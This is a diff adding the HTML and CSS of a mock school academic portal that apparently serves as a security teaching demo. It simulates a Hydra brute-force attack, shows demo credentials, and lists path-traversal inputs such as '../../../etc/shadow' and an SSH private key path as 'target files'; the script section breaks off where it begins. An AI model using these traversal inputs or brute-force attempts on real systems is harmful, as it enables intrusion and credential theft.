@@ -1,0 +1,701 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SIAKAD — SMA Negeri 1 Nusantara</title>
+<link href="https://fonts.googleapis.com/css2?family=Noto+Sans:wght@400;500;600;700&family=Noto+Serif:wght@400;600;700&family=Source+Code+Pro:wght@400;500&display=swap" rel="stylesheet">
+<style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{font-size:14px}
+:root{
+  --biru:#003580;--biru-mid:#1a4f9a;--biru-tua:#00205b;--biru-muda:#e8eef8;
+  --emas:#c8950a;--merah:#b22222;
+  --putih:#fff;--bg:#f4f6f9;--border:#d8dce5;
+  --teks:#1a1f2e;--teks-mid:#4a5568;--teks-abu:#718096;
+  --hijau:#1a7340;--merah-alert:#c0392b;--abu:#e8eaed;
+  --shadow:0 1px 4px rgba(0,0,0,.08);--shadow-md:0 2px 12px rgba(0,0,0,.1);
+  --font:'Noto Sans',sans-serif;--serif:'Noto Serif',serif;--mono:'Source Code Pro',monospace;
+}
+body{font-family:var(--font);background:var(--bg);color:var(--teks);line-height:1.6;min-height:100vh}
+.page{display:none}.page.active{display:block}
+
+/* HEADER */
+.header-instansi{background:var(--putih);border-bottom:1px solid var(--abu);padding:.75rem 0}
+.hdr-inner{max-width:1160px;margin:0 auto;padding:0 1.5rem;display:flex;align-items:center;gap:1.2rem}
+.logo-garuda{width:54px;height:54px;background:var(--emas);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:1.9rem;box-shadow:0 1px 4px rgba(0,0,0,.15);flex-shrink:0}
+.nama-instansi h1{font-family:var(--serif);font-size:1.05rem;font-weight:700;color:var(--biru-tua);line-height:1.3}
+.nama-instansi p{font-size:.73rem;color:var(--teks-mid);margin-top:.1rem}
+.hdr-right{margin-left:auto;text-align:right;font-size:.71rem;color:var(--teks-abu);line-height:1.8}
+.hdr-right strong{color:var(--teks-mid)}
+
+/* NAVBAR */
+.navbar{background:var(--biru);box-shadow:0 2px 6px rgba(0,0,0,.2);position:sticky;top:0;z-index:100}
+.nav-inner{max-width:1160px;margin:0 auto;padding:0 1.5rem;display:flex;align-items:center}
+.nav-links{display:flex}
+.nav-link{display:block;padding:.72rem 1rem;color:rgba(255,255,255,.82);font-size:.79rem;font-weight:500;cursor:pointer;transition:background .15s;border-bottom:3px solid transparent;white-space:nowrap}
+.nav-link:hover{background:rgba(255,255,255,.08);color:#fff}
+.nav-link.active{color:#fff;border-bottom-color:var(--emas);background:rgba(255,255,255,.06)}
+.nav-right{margin-left:auto;display:flex;align-items:center;gap:.5rem}
+.nav-user{display:flex;align-items:center;gap:.55rem;color:rgba(255,255,255,.88);font-size:.78rem;padding:.35rem .75rem;cursor:pointer}
+.avatar{width:28px;height:28px;background:var(--emas);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:.72rem;font-weight:700;color:var(--biru-tua)}
+.btn-keluar{padding:.36rem .8rem;background:transparent;border:1px solid rgba(255,255,255,.32);border-radius:3px;color:rgba(255,255,255,.78);font-size:.74rem;cursor:pointer;font-family:var(--font);transition:all .15s}
+.btn-keluar:hover{background:rgba(255,255,255,.1);color:#fff}
+
+/* BREADCRUMB */
+.breadcrumb{background:var(--putih);border-bottom:1px solid var(--abu);padding:.45rem 0}
+.bc-inner{max-width:1160px;margin:0 auto;padding:0 1.5rem;display:flex;align-items:center;gap:.4rem;font-size:.71rem;color:var(--teks-abu)}
+.bc-inner a{color:var(--biru);cursor:pointer}.bc-inner a:hover{text-decoration:underline}
+.bc-sep{color:#c5cad3}.bc-cur{color:var(--teks-mid);font-weight:500}
+
+/* TICKER */
+.ticker{background:#fff8e1;border-bottom:1px solid #ffe082;padding:.42rem 0;overflow:hidden;display:none}
+.ticker.show{display:block}
+.tick-inner{max-width:1160px;margin:0 auto;padding:0 1.5rem;display:flex;align-items:center;gap:.8rem;overflow:hidden}
+.tick-label{background:#e65100;color:#fff;font-size:.63rem;font-weight:700;padding:.13rem .5rem;border-radius:2px;white-space:nowrap;flex-shrink:0}
+.tick-text{font-size:.71rem;color:#5d4037;white-space:nowrap;animation:tickScroll 22s linear infinite}
+@keyframes tickScroll{from{transform:translateX(0)}to{transform:translateX(-50%)}}
+
+/* LAYOUT */
+.main-wrap{max-width:1160px;margin:1.4rem auto;padding:0 1.5rem;display:grid;gap:1.4rem}
+.two-col{grid-template-columns:220px 1fr}
+.single{grid-template-columns:1fr;max-width:540px}
+
+/* SIDEBAR */
+.sidebar{display:flex;flex-direction:column;gap:.15rem}
+.sb-heading{font-size:.63rem;font-weight:700;color:var(--teks-abu);text-transform:uppercase;letter-spacing:.08em;padding:.55rem .7rem .2rem;display:block}
+.sb-link{display:flex;align-items:center;gap:.6rem;padding:.52rem .7rem;border-radius:4px;cursor:pointer;font-size:.79rem;color:var(--teks-mid);transition:all .12s;border-left:3px solid transparent}
+.sb-link:hover{background:var(--biru-muda);color:var(--biru)}
+.sb-link.active{background:var(--biru-muda);color:var(--biru);font-weight:600;border-left-color:var(--biru);padding-left:calc(.7rem - 3px)}
+.sb-link .si{font-size:.88rem;width:18px;text-align:center}
+.sb-divider{height:1px;background:var(--abu);margin:.35rem 0}
+
+/* CARD */
+.card{background:var(--putih);border:1px solid var(--border);border-radius:6px;box-shadow:var(--shadow)}
+.card-head{padding:.8rem 1.2rem;border-bottom:1px solid var(--abu);display:flex;align-items:center;justify-content:space-between}
+.card-head h3{font-size:.86rem;font-weight:700;color:var(--teks)}
+.card-body{padding:1.2rem}.card-body.p0{padding:0}
+
+/* TABLE */
+.tbl{width:100%;border-collapse:collapse}
+.tbl thead th{background:var(--bg);border-bottom:2px solid var(--abu);padding:.55rem 1rem;text-align:left;font-size:.68rem;font-weight:700;color:var(--teks-abu);text-transform:uppercase;letter-spacing:.05em}
+.tbl tbody td{padding:.62rem 1rem;font-size:.79rem;border-bottom:1px solid var(--abu);color:var(--teks)}
+.tbl tbody tr:last-child td{border-bottom:none}
+.tbl tbody tr:hover td{background:#fafbfc}
+
+/* BADGE */
+.badge{display:inline-block;font-size:.63rem;font-weight:600;padding:.16rem .52rem;border-radius:3px;white-space:nowrap}
+.b-merah{background:#fde8e8;color:#9b1c1c;border:1px solid #fca5a5}
+.b-hijau{background:#ecfdf5;color:#065f46;border:1px solid #6ee7b7}
+.b-biru{background:#eff6ff;color:#1e40af;border:1px solid #bfdbfe}
+.b-kuning{background:#fffbeb;color:#92400e;border:1px solid #fde68a}
+.b-abu{background:#f1f5f9;color:#475569;border:1px solid #cbd5e1}
+
+/* STAT */
+.stat-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:1rem}
+.stat-item{background:var(--putih);border:1px solid var(--border);border-radius:6px;padding:1.05rem 1.15rem;box-shadow:var(--shadow);position:relative}
+.si-label{font-size:.69rem;color:var(--teks-abu);font-weight:500;margin-bottom:.32rem}
+.si-val{font-size:1.5rem;font-weight:700;color:var(--teks);line-height:1}
+.si-note{font-size:.68rem;margin-top:.28rem}
+.si-note.naik{color:var(--merah-alert)}.si-note.turun{color:var(--hijau)}.si-note.netral{color:var(--teks-abu)}
+.si-ico{position:absolute;top:.9rem;right:.9rem;font-size:1.5rem;opacity:.14}
+
+/* SECTION TITLE */
+.sec-title{font-family:var(--serif);font-size:.93rem;font-weight:700;color:var(--biru-tua);margin-bottom:.9rem;padding-bottom:.45rem;border-bottom:2px solid var(--biru-muda);display:flex;align-items:center;gap:.45rem}
+
+/* PENGUMUMAN */
+.peng-item{padding:.75rem 0;border-bottom:1px solid var(--abu);display:flex;align-items:flex-start;gap:.75rem}
+.peng-item:last-child{border-bottom:none}
+.peng-date{background:var(--biru);color:#fff;border-radius:4px;text-align:center;padding:.22rem .42rem;min-width:40px;font-size:.62rem;font-weight:700;line-height:1.3;flex-shrink:0}
+.peng-date .day{font-size:1.05rem;display:block;line-height:1}
+.peng-title{font-size:.8rem;font-weight:600;color:var(--teks);line-height:1.4}
+.peng-meta{font-size:.68rem;color:var(--teks-abu);margin-top:.12rem}
+
+/* JADWAL */
+.jadwal-item{display:flex;align-items:center;gap:.75rem;padding:.55rem .75rem;border-radius:4px;border-left:3px solid;background:var(--bg);margin-bottom:.4rem}
+.jadwal-item.mtk{border-color:#1a56db}.jadwal-item.ipa{border-color:#057a55}
+.jadwal-item.bhs{border-color:#c27803}.jadwal-item.ips{border-color:#9f1239}.jadwal-item.tik{border-color:#6d28d9}
+.jadwal-waktu{font-family:var(--mono);font-size:.68rem;color:var(--teks-abu);min-width:88px}
+.jadwal-mapel{font-size:.79rem;font-weight:600;color:var(--teks)}
+.jadwal-guru{font-size:.68rem;color:var(--teks-abu)}
+.jadwal-ruang{margin-left:auto;font-size:.68rem;color:var(--teks-abu);background:var(--putih);padding:.13rem .42rem;border-radius:3px;border:1px solid var(--abu)}
+
+/* SERVER LOG */
+.syslog-card{background:#1e293b;border:1px solid #334155;border-radius:6px;overflow:hidden;margin-top:1.4rem}
+.syslog-head{background:#0f172a;padding:.52rem 1rem;display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid #334155}
+.syslog-title{font-family:var(--mono);font-size:.63rem;color:#64748b}
+.syslog-live{font-size:.6rem;color:#4ade80;display:flex;align-items:center;gap:.35rem}
+.syslog-live::before{content:'';width:6px;height:6px;background:#4ade80;border-radius:50%;animation:blink 1.4s infinite}
+.syslog-body{padding:.6rem .9rem;height:138px;overflow-y:auto;font-family:var(--mono);font-size:.63rem;line-height:1.95}
+.syslog-body::-webkit-scrollbar{width:4px}.syslog-body::-webkit-scrollbar-thumb{background:#334155}
+.sl-ts{color:#475569}.sl-ip{color:#7dd3fc}.sl-ipr{color:#fca5a5}
+.sl-verb{color:#fbbf24;font-weight:500}.sl-path{color:#c4b5fd}
+.sl-200{color:#86efac}.sl-401{color:#fca5a5}.sl-ua{color:#334155}.sl-warn{color:#fb923c;font-weight:600}
+
+/* ═══ LOGIN PAGE ═══ */
+.login-wrap{min-height:calc(100vh - 105px);display:flex;align-items:flex-start;justify-content:center;padding:2.4rem 1rem 4rem}
+.login-grid{display:grid;grid-template-columns:1fr 370px;max-width:800px;width:100%;background:var(--putih);border:1px solid var(--border);border-radius:8px;box-shadow:var(--shadow-md);overflow:hidden}
+.login-left{background:var(--biru);padding:2.4rem;display:flex;flex-direction:column;justify-content:space-between}
+.ll-logo{font-size:2.8rem;margin-bottom:.9rem}
+.ll-h2{font-family:var(--serif);font-size:1.25rem;color:#fff;line-height:1.4;margin-bottom:.55rem}
+.ll-p{color:rgba(255,255,255,.68);font-size:.78rem;line-height:1.75}
+.ll-features{margin-top:1.4rem;display:flex;flex-direction:column;gap:.45rem}
+.ll-feat{display:flex;align-items:flex-start;gap:.55rem;color:rgba(255,255,255,.72);font-size:.75rem}
+.ll-ico{color:var(--emas);margin-top:.05rem}
+
+/* IIS widget in login */
+.iis-widget{background:rgba(0,0,0,.22);border:1px solid rgba(255,255,255,.1);border-radius:5px;margin-top:1.2rem;overflow:hidden;display:none}
+.iis-w-head{background:rgba(0,0,0,.18);padding:.38rem .72rem;display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid rgba(255,255,255,.06)}
+.iis-w-title{font-family:var(--mono);font-size:.58rem;color:rgba(255,255,255,.32)}
+.iis-badge{font-size:.56rem;background:#dc2626;color:#fff;padding:.1rem .38rem;border-radius:2px;animation:blinkBadge 1.2s infinite}
+@keyframes blinkBadge{0%,100%{opacity:1}50%{opacity:.45}}
+.iis-w-body{padding:.5rem .72rem;height:88px;overflow:hidden}
+.iis-line{font-family:var(--mono);font-size:.58rem;line-height:1.95;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.il-ts{color:rgba(255,255,255,.24)}.il-ip-n{color:#93c5fd}.il-ip-a{color:#fca5a5}
+.il-verb{color:#fbbf24}.il-path{color:rgba(255,255,255,.52)}.il-200{color:#86efac}.il-401{color:#fca5a5}
+.il-ua-n{color:rgba(255,255,255,.18)}.il-ua-a{color:#fdba74}
+
+.ll-footer{margin-top:auto;padding-top:1.4rem;border-top:1px solid rgba(255,255,255,.14);font-size:.66rem;color:rgba(255,255,255,.38);line-height:1.8}
+
+/* Form right */
+.login-right{padding:2.4rem 2rem;display:flex;flex-direction:column;justify-content:center}
+.lf-head{margin-bottom:1.4rem}
+.lf-head h3{font-size:.98rem;font-weight:700;color:var(--teks)}
+.lf-head p{font-size:.73rem;color:var(--teks-abu);margin-top:.18rem}
+.form-group{margin-bottom:1.05rem}
+.form-label{display:block;font-size:.73rem;font-weight:600;color:var(--teks-mid);margin-bottom:.38rem}
+.form-control{width:100%;padding:.58rem .78rem;border:1.5px solid var(--border);border-radius:4px;font-family:var(--font);font-size:.84rem;color:var(--teks);background:var(--putih);outline:none;transition:border-color .15s,box-shadow .15s}
+.form-control:focus{border-color:var(--biru);box-shadow:0 0 0 3px rgba(0,53,128,.1)}
+.form-control.is-invalid{border-color:var(--merah-alert);background:#fff8f8}
+.form-control.is-valid{border-color:var(--hijau)}
+.form-hint{font-size:.68rem;color:var(--teks-abu);margin-top:.28rem}
+.hint-box{background:#fffbeb;border:1px solid #fde68a;border-radius:4px;padding:.55rem .75rem;font-size:.7rem;color:#78350f;margin-bottom:1.05rem;line-height:1.65}
+.hint-box strong{display:block;margin-bottom:.15rem;font-size:.72rem}
+.btn-masuk{width:100%;padding:.62rem;background:var(--biru);color:#fff;border:none;border-radius:4px;cursor:pointer;font-family:var(--font);font-size:.84rem;font-weight:600;transition:background .15s;margin-top:.25rem}
+.btn-masuk:hover{background:var(--biru-mid)}
+.alert-form{display:none;padding:.58rem .78rem;border-radius:4px;font-size:.75rem;margin-bottom:.95rem;align-items:flex-start;gap:.48rem}
+.alert-form.show{display:flex}
+.alert-danger{background:#fde8e8;border:1px solid #fca5a5;color:#9b1c1c}
+.divider-or{display:flex;align-items:center;gap:.7rem;font-size:.68rem;color:var(--teks-abu);margin:.95rem 0}
+.divider-or::before,.divider-or::after{content:'';flex:1;height:1px;background:var(--abu)}
+.btn-sim{width:100%;padding:.58rem;background:var(--putih);border:1.5px solid #fcd9a8;border-radius:4px;cursor:pointer;font-family:var(--font);font-size:.76rem;font-weight:600;color:#9a3412;transition:all .15s;display:flex;align-items:center;justify-content:center;gap:.4rem}
+.btn-sim:hover{background:#fff8f0;border-color:#f97316}
+.btn-sim:disabled{opacity:.6;cursor:not-allowed}
+
+/* BF incoming */
+.bf-box{background:#fff8f0;border:1px solid #fcd9a8;border-radius:5px;padding:.78rem .95rem;margin-top:.95rem;display:none}
+.bf-box.show{display:block}
+.bf-box-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:.48rem}
+.bf-box-title{font-size:.7rem;font-weight:700;color:#9a3412;display:flex;align-items:center;gap:.38rem}
+.bf-box-src{font-family:var(--mono);font-size:.63rem;color:#6b7280}
+.bf-log{height:78px;overflow-y:auto;font-family:var(--mono);font-size:.61rem;line-height:1.9;margin-bottom:.48rem}
+.bf-log::-webkit-scrollbar{width:3px}.bf-log::-webkit-scrollbar-thumb{background:#fcd9a8}
+.bfl-ts{color:#9a3412}.bfl-u{color:#1e40af}.bfl-p{color:#7c3aed}
+.bfl-fail{color:#dc2626}.bfl-ok{color:#15803d;font-weight:700}
+.bf-bar-wrap{background:#fcd9a8;height:3px;border-radius:2px;overflow:hidden;margin-bottom:.28rem}
+.bf-bar-fill{height:100%;background:#ea580c;transition:width .15s}
+.bf-bar-text{font-size:.61rem;color:#9a3412;font-family:var(--mono)}
+
+/* ═══ FILE MANAGER ═══ */
+.vuln-note{background:#fff8f0;border:1px solid #fcd9a8;border-left:4px solid #f97316;border-radius:4px;padding:.75rem .95rem;margin-bottom:1rem;font-size:.76rem;line-height:1.7;color:#7c2d12}
+.vuln-note strong{font-weight:700;color:#9a3412}
+.fm-path-bar{background:var(--putih);border:1px solid var(--border);border-radius:4px;padding:.42rem .78rem;font-family:var(--mono);font-size:.73rem;color:var(--teks-mid);display:flex;align-items:center;gap:.32rem;margin-bottom:1rem}
+.fmp-vuln{color:#dc2626;font-weight:600;background:#fee2e2;padding:0 .28rem;border-radius:2px}
+.fm-head{display:grid;grid-template-columns:3fr 1fr 1.2fr 1fr;padding:.5rem 1rem;background:var(--bg);border-bottom:2px solid var(--abu);font-size:.66rem;font-weight:700;color:var(--teks-abu);text-transform:uppercase;letter-spacing:.05em}
+.fm-row{display:grid;grid-template-columns:3fr 1fr 1.2fr 1fr;padding:.6rem 1rem;border-bottom:1px solid var(--abu);align-items:center;cursor:pointer;transition:background .1s;font-size:.79rem}
+.fm-row:last-child{border-bottom:none}.fm-row:hover{background:#f8faff}.fm-row.traversed{background:#fff8f0!important}
+.fm-name{display:flex;align-items:center;gap:.55rem;color:var(--biru);font-weight:500}
+.fm-name.warn{color:#b45309}
+.fm-size{font-family:var(--mono);font-size:.7rem;color:var(--teks-abu)}
+.fm-date{font-size:.73rem;color:var(--teks-abu)}
+.fm-perm{font-family:var(--mono);font-size:.66rem}
+.perm-ok{color:var(--teks-abu)}.perm-bad{color:#dc2626;font-weight:600}
+
+.payload-list{display:flex;flex-direction:column;gap:.38rem;margin-bottom:1rem}
+.pl-item{display:flex;align-items:center;gap:.75rem;padding:.58rem .88rem;background:var(--putih);border:1px solid var(--border);border-radius:4px;cursor:pointer;transition:all .12s}
+.pl-item:hover{border-color:#f97316;background:#fff8f0}.pl-item.active{border-color:#f97316;background:#fff8f0}
+.pl-num{font-size:.63rem;font-weight:700;color:#9a3412;min-width:50px;font-family:var(--mono)}
+.pl-title{font-size:.79rem;font-weight:600;color:var(--teks);flex:1}
+.pl-payload{font-family:var(--mono);font-size:.62rem;color:#dc2626;background:#fee2e2;padding:.14rem .38rem;border-radius:2px;max-width:220px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+
+/* TERMINAL */
+.term-card{background:#1e293b;border:1px solid #334155;border-radius:6px;overflow:hidden;margin-top:1.4rem}
+.term-head{background:#0f172a;padding:.52rem 1rem;display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid #334155}
+.term-title{font-family:var(--mono);font-size:.66rem;color:#f87171;display:flex;align-items:center;gap:.48rem}
+.term-src{font-size:.58rem;background:rgba(59,130,246,.14);color:#93c5fd;padding:.1rem .42rem;border-radius:2px;border:1px solid rgba(59,130,246,.22)}
+.term-cmd{display:flex;align-items:center;gap:.5rem;padding:.58rem .88rem;border-bottom:1px solid #1e293b;background:#0f172a}
+.term-prompt{font-family:var(--mono);font-size:.68rem;color:#64748b;white-space:nowrap}
+.term-input{flex:1;background:#1e293b;border:1px solid #334155;border-radius:3px;padding:.36rem .62rem;font-family:var(--mono);font-size:.7rem;color:#e2e8f0;outline:none}
+.term-input:focus{border-color:#60a5fa}
+.term-send{padding:.36rem .88rem;background:rgba(239,68,68,.11);border:1px solid rgba(239,68,68,.24);color:#f87171;border-radius:3px;cursor:pointer;font-family:var(--mono);font-size:.66rem;transition:all .15s}
+.term-send:hover{background:rgba(239,68,68,.2)}
+.term-out{padding:.72rem .88rem;font-family:var(--mono);font-size:.66rem;line-height:1.95;min-height:56px}
+.r-h{color:#4ade80}.r-hd{color:#64748b}.r-b{color:#e2e8f0}
+.r-r{color:#f87171}.r-a{color:#fbbf24}.r-g{color:#86efac}.r-bl{color:#93c5fd}.r-mu{color:#475569}
+
+/* FOOTER */
+.footer{background:var(--biru-tua);color:rgba(255,255,255,.5);text-align:center;padding:1.15rem;font-size:.69rem;margin-top:2.5rem;line-height:1.8}
+.footer strong{color:rgba(255,255,255,.78)}
+
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.2}}
+@keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+.fade-in{animation:fadeIn .4s ease both}
+</style>
+</head>
+<body>
+
+<!-- ═══════════════════════════════════
+     LOGIN PAGE
+═══════════════════════════════════ -->
+<div id="page-login" class="page active">
+  <div class="header-instansi">
+    <div class="hdr-inner">
+      <div class="logo-garuda">🦅</div>
+      <div class="nama-instansi">
+        <h1>SMA NEGERI 1 NUSANTARA</h1>
+        <p>Jl. Pendidikan No. 1, Kec. Cendekia, Kota Nusantara — Jawa Tengah</p>
+      </div>
+      <div class="hdr-right">
+        <strong>NPSN:</strong> 20301001 &nbsp;|&nbsp; <strong>Akreditasi:</strong> A (Unggul)<br>
+        <strong>Telp:</strong> (024) 7600-1234 &nbsp;|&nbsp; sman1nusantara.sch.id
+      </div>
+    </div>
+  </div>
+  <div class="navbar">
+    <div class="nav-inner">
+      <div class="nav-links">
+        <span class="nav-link active">Beranda</span>
+        <span class="nav-link">Profil Sekolah</span>
+        <span class="nav-link">Akademik</span>
+        <span class="nav-link">Pengumuman</span>
+        <span class="nav-link">Kontak</span>
+      </div>
+    </div>
+  </div>
+  <div class="ticker" id="ticker">
+    <div class="tick-inner">
+      <span class="tick-label">⚠ PERINGATAN SISTEM</span>
+      <span class="tick-text">SISTEM KEAMANAN: Terdeteksi percobaan login berulang dari IP 192.168.1.50 — Tim IT sedang menangani — SISTEM KEAMANAN: Terdeteksi percobaan login berulang dari IP 192.168.1.50 — Tim IT sedang menangani —&nbsp;</span>
+    </div>
+  </div>
+
+  <div class="login-wrap">
+    <div class="login-grid">
+      <!-- Kiri -->
+      <div class="login-left">
+        <div>
+          <div class="ll-logo">🎓</div>
+          <div class="ll-h2">Sistem Informasi Akademik<br>SMAN 1 Nusantara</div>
+          <div class="ll-p">Portal resmi untuk guru, siswa, dan tenaga kependidikan. Masukkan NIP/NIS dan kata sandi yang telah diberikan oleh administrator sekolah.</div>
+          <div class="ll-features">
+            <div class="ll-feat"><span class="ll-ico">✓</span> Informasi nilai dan rapor digital</div>
+            <div class="ll-feat"><span class="ll-ico">✓</span> Jadwal pelajaran &amp; absensi online</div>
+            <div class="ll-feat"><span class="ll-ico">✓</span> Pengumuman &amp; surat resmi sekolah</div>
+            <div class="ll-feat"><span class="ll-ico">✓</span> Manajemen dokumen &amp; arsip digital</div>
+          </div>
+          <div class="iis-widget" id="iis-widget">
+            <div class="iis-w-head">
+              <span class="iis-w-title">IIS ACCESS LOG — Windows Server 2022</span>
+              <span class="iis-badge">BRUTE FORCE DETECTED</span>
+            </div>
+            <div class="iis-w-body" id="iis-body">
+              <div class="iis-line"><span class="il-ts">10:32:08</span> <span class="il-ip-a">192.168.1.50</span> <span class="il-verb">POST</span> <span class="il-path">/login</span> <span class="il-401">401</span> <span class="il-ua-a">Hydra/9.4</span></div>
+              <div class="iis-line"><span class="il-ts">10:32:09</span> <span class="il-ip-a">192.168.1.50</span> <span class="il-verb">POST</span> <span class="il-path">/login</span> <span class="il-401">401</span> <span class="il-ua-a">Hydra/9.4</span></div>
+            </div>
+          </div>
+        </div>
+        <div class="ll-footer">
+          © 2024 SMA Negeri 1 Nusantara · Akses tidak sah dilarang<br>
+          Seluruh aktivitas dicatat dan dimonitor · IIS/10.0 Windows Server 2022
+        </div>
+      </div>
+
+      <!-- Kanan: Form -->
+      <div class="login-right">
+        <div class="lf-head">
+          <h3>Masuk ke Akun Anda</h3>
+          <p>Gunakan NIP/NIS dan kata sandi Anda</p>
+        </div>
+        <div id="login-alert" class="alert-form alert-danger">
+          <span>⚠</span><span id="alert-msg">NIP/NIS atau kata sandi tidak valid.</span>
+        </div>
+        <div class="hint-box">
+          <strong>📌 Info Demo</strong>
+          Login manual: <code>admin</code> / <code>password123</code><br>
+          Atau gunakan tombol simulasi Hydra di bawah.
+        </div>
+        <div class="form-group">
+          <label class="form-label">NIP / NIS</label>
+          <input id="inp-user" class="form-control" type="text" value="admin" placeholder="Contoh: 199208152015041001">
+          <div class="form-hint">Gunakan NIP untuk guru/staf, NIS untuk siswa</div>
+        </div>
+        <div class="form-group">
+          <label class="form-label">Kata Sandi</label>
+          <input id="inp-pass" class="form-control" type="password" placeholder="Masukkan kata sandi" onkeydown="if(event.key==='Enter')doLogin()">
+        </div>
+        <button class="btn-masuk" onclick="doLogin()">Masuk ke Sistem</button>
+        <div class="divider-or">atau simulasikan serangan dari Kali Linux</div>
+        <button class="btn-sim" id="btn-bf" onclick="startBF()">⚡ Simulasi Hydra Brute Force dari Kali Linux</button>
+        <div class="bf-box" id="bf-box">
+          <div class="bf-box-head">
+            <div class="bf-box-title">⚡ Hydra v9.4 — sedang menyerang</div>
+            <div class="bf-box-src">192.168.1.50 → 192.168.1.100</div>
+          </div>
+          <div class="bf-log" id="bf-log"></div>
+          <div class="bf-bar-wrap"><div class="bf-bar-fill" id="bf-fill" style="width:0%"></div></div>
+          <div class="bf-bar-text" id="bf-text">0 / 20 percobaan</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="footer">
+    <strong>Dinas Pendidikan Kota Nusantara</strong> · Didukung Divisi TI Sekolah<br>
+    Hak Cipta © 2024 · SIAKAD v4.2.1
+  </div>
+</div>
+
+
+<!-- ═══════════════════════════════════
+     DASHBOARD PAGE
+═══════════════════════════════════ -->
+<div id="page-dashboard" class="page">
+  <div class="header-instansi">
+    <div class="hdr-inner">
+      <div class="logo-garuda">🦅</div>
+      <div class="nama-instansi">
+        <h1>SMA NEGERI 1 NUSANTARA</h1>
+        <p>Sistem Informasi Akademik (SIAKAD) — Panel Utama</p>
+      </div>
+      <div class="hdr-right">Tahun Pelajaran 2024/2025<br>Semester Ganjil · <strong id="dash-tgl"></strong></div>
+    </div>
+  </div>
+  <div class="navbar">
+    <div class="nav-inner">
+      <div class="nav-links">
+        <span class="nav-link active" onclick="goDashboard()">Beranda</span>
+        <span class="nav-link" onclick="goDir()">Manajemen Dokumen</span>
+        <span class="nav-link">Akademik</span>
+        <span class="nav-link">Kepegawaian</span>
+        <span class="nav-link">Keuangan</span>
+      </div>
+      <div class="nav-right">
+        <div class="nav-user"><div class="avatar" id="dash-av">A</div><span id="dash-un">admin</span></div>
+        <button class="btn-keluar" onclick="doLogout()">Keluar</button>
+      </div>
+    </div>
+  </div>
+  <div class="breadcrumb">
+    <div class="bc-inner"><a>SIAKAD</a><span class="bc-sep">›</span><span class="bc-cur">Beranda</span></div>
+  </div>
+  <div class="main-wrap two-col fade-in">
+    <aside class="sidebar">
+      <div class="sb-heading">Menu Utama</div>
+      <div class="sb-link active" onclick="goDashboard()"><span class="si">🏠</span> Beranda</div>
+      <div class="sb-link" onclick="goDir()"><span class="si">📁</span> Manajemen Dokumen</div>
+      <div class="sb-link"><span class="si">📊</span> Laporan &amp; Statistik</div>
+      <div class="sb-divider"></div>
+      <div class="sb-heading">Akademik</div>
+      <div class="sb-link"><span class="si">📅</span> Jadwal Pelajaran</div>
+      <div class="sb-link"><span class="si">✅</span> Absensi Siswa</div>
+      <div class="sb-link"><span class="si">📝</span> Nilai &amp; Rapor</div>
+      <div class="sb-link"><span class="si">🎓</span> Data Siswa</div>
+      <div class="sb-divider"></div>
+      <div class="sb-heading">Administrasi</div>
+      <div class="sb-link"><span class="si">👔</span> Data Guru &amp; Staf</div>
+      <div class="sb-link"><span class="si">💰</span> Keuangan Sekolah</div>
+      <div class="sb-link"><span class="si">📢</span> Pengumuman</div>
+      <div class="sb-link"><span class="si">⚙️</span> Pengaturan Sistem</div>
+    </aside>
+    <main id="dash-main"></main>
+  </div>
+  <div class="footer"><strong>SMA Negeri 1 Nusantara</strong> · SIAKAD v4.2.1 · © 2024 Dinas Pendidikan Kota Nusantara</div>
+</div>
+
+
+<!-- ═══════════════════════════════════
+     FILE MANAGER PAGE
+═══════════════════════════════════ -->
+<div id="page-directory" class="page">
+  <div class="header-instansi">
+    <div class="hdr-inner">
+      <div class="logo-garuda">🦅</div>
+      <div class="nama-instansi">
+        <h1>SMA NEGERI 1 NUSANTARA</h1>
+        <p>Sistem Informasi Akademik — Manajemen Dokumen</p>
+      </div>
+    </div>
+  </div>
+  <div class="navbar">
+    <div class="nav-inner">
+      <div class="nav-links">
+        <span class="nav-link" onclick="goDashboard()">Beranda</span>
+        <span class="nav-link active" onclick="goDir()">Manajemen Dokumen</span>
+        <span class="nav-link">Akademik</span>
+      </div>
+      <div class="nav-right">
+        <div class="nav-user"><div class="avatar" id="dir-av">A</div><span id="dir-un">admin</span></div>
+        <button class="btn-keluar" onclick="doLogout()">Keluar</button>
+      </div>
+    </div>
+  </div>
+  <div class="breadcrumb">
+    <div class="bc-inner">
+      <a onclick="goDashboard()">SIAKAD</a><span class="bc-sep">›</span>
+      <a onclick="goDir()">Manajemen Dokumen</a><span class="bc-sep">›</span>
+      <span class="bc-cur" id="bc-cur">Dokumen Sekolah</span>
+    </div>
+  </div>
+  <div class="main-wrap two-col fade-in">
+    <aside class="sidebar">
+      <div class="sb-heading">Navigasi</div>
+      <div class="sb-link" onclick="goDashboard()"><span class="si">🏠</span> Beranda</div>
+      <div class="sb-link active"><span class="si">📁</span> Dokumen Sekolah</div>
+      <div class="sb-divider"></div>
+      <div class="sb-heading">Target File</div>
+      <div class="sb-link" onclick="traverseFile('../../../etc/passwd')"><span class="si">👤</span> /etc/passwd</div>
+      <div class="sb-link" onclick="traverseFile('../../../etc/shadow')"><span class="si">🔑</span> /etc/shadow</div>
+      <div class="sb-link" onclick="traverseFile('../../../etc/hosts')"><span class="si">🌐</span> /etc/hosts</div>
+      <div class="sb-link" onclick="traverseFile('../../../home/admin/.ssh/id_rsa')"><span class="si">🗝️</span> SSH Private Key</div>
+      <div class="sb-link" onclick="traverseFile('../../../var/log/auth.log')"><span class="si">📋</span> auth.log</div>
+      <div class="sb-link" onclick="traverseFile('../../../proc/version')"><span class="si">💻</span> /proc/version</div>
+    </aside>
+    <main id="dir-main"></main>
+  </div>
+  <div class="footer"><strong>SMA Negeri 1 Nusantara</strong> · SIAKAD v4.2.1 · © 2024</div>
+</div>
+
+
+<script>
